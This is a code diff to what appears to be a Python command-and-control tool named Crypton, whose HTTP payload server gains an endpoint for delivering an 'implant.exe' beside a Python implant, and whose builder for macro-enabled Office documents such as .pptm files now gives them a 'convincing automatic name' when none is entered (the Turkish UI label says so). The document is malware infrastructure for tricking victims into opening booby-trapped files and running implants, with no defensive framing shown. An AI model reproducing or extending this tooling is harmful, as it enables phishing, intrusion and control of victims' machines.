@@ -40,6 +40,8 @@ RECEIVED_DIR = os.path.join(os.path.dirname(os.path.abspath(__file__)),
                             "received")
 IMPLANT_FILE = os.path.join(os.path.dirname(os.path.abspath(__file__)),
                             "crypton_implant.py")
+IMPLANT_EXE = os.path.join(os.path.dirname(os.path.abspath(__file__)),
+                           "implant.exe")
 
 VT_API_URL = "https://www.virustotal.com/api/v3"
 
@@ -145,6 +147,11 @@ class PayloadHandler(http.server.BaseHTTPRequestHandler):
     def do_GET(self):
         if self.path.startswith("/implant.py"):
             self._serve_implant()
+        elif self.path.startswith("/implant.exe"):
+            if os.path.exists(IMPLANT_EXE):
+                self._serve_file(IMPLANT_EXE)
+            else:
+                self.send_error(404)
         elif self.path.startswith("/file/"):
             name = os.path.basename(self.path[6:])
             path = os.path.join(FILES_DIR, name)
@@ -419,10 +426,9 @@ class CryptonC2App:
                           ("📽 PowerPoint (.pptm)", "powerpoint")):
             ttk.Radiobutton(row1, text=text, variable=self.doc_kind,
                             value=val).pack(side="left", padx=(0, 14))
-        ttk.Label(row1, text="Dosya adı:", style="Panel.TLabel"
-                  ).pack(side="left", padx=(10, 4))
+        ttk.Label(row1, text="Dosya adı (boş = inandırıcı otomatik isim):",
+                  style="Panel.TLabel").pack(side="left", padx=(10, 4))
         self.doc_name = ttk.Entry(row1, width=28)
-        self.doc_name.insert(0, "Crypton_Rapor")
         self.doc_name.pack(side="left")
 
         row2 = tk.Frame(box, bg=self.C_PANEL)
